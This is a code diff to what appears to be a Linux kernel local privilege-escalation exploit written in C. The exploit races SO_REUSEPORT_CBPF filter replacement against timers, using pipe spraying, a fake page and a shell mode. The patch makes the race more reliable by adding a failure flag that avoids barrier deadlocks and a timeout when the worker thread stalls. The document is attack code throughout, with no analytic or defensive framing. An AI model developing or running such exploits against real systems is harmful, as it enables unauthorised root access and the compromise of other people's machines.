@@ -2044,6 +2044,7 @@ static int kn_pipes[KN_PIPES][2];
 static unsigned char kn_fake[PAGE] __attribute__((aligned(4096)));
 static pid_t kn_storm_pid = -1;
 static _Atomic int kn_stop;
+static _Atomic int kn_fail;
 static _Atomic unsigned long kn_epoch;
 static pthread_barrier_t kn_bar;
 static long kn_worker_delay = 40000;
@@ -2250,9 +2251,10 @@ static void *kn_worker(void *arg)
         r = alt ? &kn_pa : &kn_pb;
         alt = !alt;
         if (setsockopt(kn_socks[0], SOL_SOCKET, KN_SOL_CBPF, r, sizeof(*r))) {
-            logf("[-] REUSEPORT_CBPF replace failed errno=%d\n", errno);
-            atomic_store(&kn_stop, 1);
-            break;
+            /* Keep walking the barriers: the main thread waits on them, so a
+             * bare break here would deadlock it. */
+            if (!atomic_exchange(&kn_fail, 1))
+                logf("[-] REUSEPORT_CBPF replace failed errno=%d\n", errno);
         }
 
         while (cursor < KN_PIPES) {
@@ -2272,6 +2274,10 @@ static void *kn_worker(void *arg)
             }
         }
         pthread_barrier_wait(&kn_bar);
+        if (atomic_load(&kn_fail)) {
+            atomic_store(&kn_stop, 1);
+            break;
+        }
     }
     return NULL;
 }
@@ -2400,8 +2406,19 @@ static int kn_main(int shell_mode, const char *cmd)
 
         pthread_barrier_wait(&kn_bar);
         race_round++;
-        while (atomic_load(&kn_epoch) < race_round)
-            ;
+        {
+            unsigned long long t0 = kn_now_ns();
+
+            while (atomic_load(&kn_epoch) < race_round) {
+                if (kn_now_ns() - t0 > 500000000ULL) {
+                    logf("[-] worker stalled before replace; aborting\n");
+                    atomic_store(&kn_stop, 1);
+                    break;
+                }
+            }
+            if (atomic_load(&kn_stop))
+                break;
+        }
         kn_busy(3000);
 
         memset(&its, 0, sizeof(its));
@@ -2429,9 +2446,11 @@ static int kn_main(int shell_mode, const char *cmd)
         iter++;
         if (iter % 200 == 0)
             logf("[*] iteration=%lu timer_ns=%ld\n", iter, timer_ns);
-        if (iter >= max_iter)
+        if (iter >= max_iter || atomic_load(&kn_fail))
             atomic_store(&kn_stop, 1);
         pthread_barrier_wait(&kn_bar);
+        if (atomic_load(&kn_fail))
+            break;
     }
 
     pthread_barrier_wait(&kn_bar);
